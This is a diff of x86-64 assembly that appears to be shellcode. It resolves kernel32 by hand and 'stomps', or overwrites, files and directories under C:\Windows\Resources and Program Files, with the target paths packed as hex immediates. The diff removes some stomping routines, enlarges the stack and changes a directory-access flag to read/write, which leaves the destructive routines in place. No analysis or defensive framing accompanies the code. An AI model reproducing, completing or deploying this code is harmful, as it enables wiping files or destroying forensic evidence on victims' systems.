@@ -9,7 +9,7 @@ start:
     push r14
     push r15
     mov rbp, rsp
-    sub rsp, 512
+    sub rsp, 4096
     and rsp, 0xFFFFFFFFFFFFFFF0
 
 resolve_kernel32:
@@ -148,44 +148,6 @@ stomp_resources_dll:
     mov byte ptr [rbp - 219], 0
     call stomp_file
 
-stomp_config_ini:
-    mov rax, 0x6f646e69575c3a43
-    mov [rbp - 256], rax
-    mov rax, 0x756f7365525c7377
-    mov [rbp - 248], rax
-    mov rax, 0x6c71535c73656372
-    mov [rbp - 240], rax
-    mov rax, 0x6f43726574697257
-    mov [rbp - 232], rax
-    mov rax, 0x696e692e6769666e
-    mov [rbp - 224], rax
-    mov byte ptr [rbp - 216], 0
-    call stomp_file
-
-stomp_logger_txt:
-    mov rax, 0x6f646e69575c3a43
-    mov [rbp - 256], rax
-    mov rax, 0x756f7365525c7377
-    mov [rbp - 248], rax
-    mov rax, 0x6c71535c73656372
-    mov [rbp - 240], rax
-    mov rax, 0x6f4c726574697257
-    mov [rbp - 232], rax
-    mov rax, 0x7478742e72656767
-    mov [rbp - 224], rax
-    mov byte ptr [rbp - 216], 0
-    call stomp_file
-
-stomp_resources_dir:
-    mov rax, 0x6f646e69575c3a43
-    mov [rbp - 256], rax
-    mov rax, 0x756f7365525c7377
-    mov [rbp - 248], rax
-    mov eax, 0x73656372
-    mov [rbp - 240], eax
-    mov byte ptr [rbp - 236], 0
-    call stomp_dir
-
 stomp_jobs:
     mov rax, 0x72676f72505c3a43
     mov [rbp - 256], rax
@@ -252,7 +214,7 @@ stomp_file:
 
 stomp_dir:
     lea rcx, [rbp - 256]
-    mov edx, 0x100
+    mov edx, 0xC0000000
     mov r8d, 7
     xor r9, r9
     sub rsp, 56
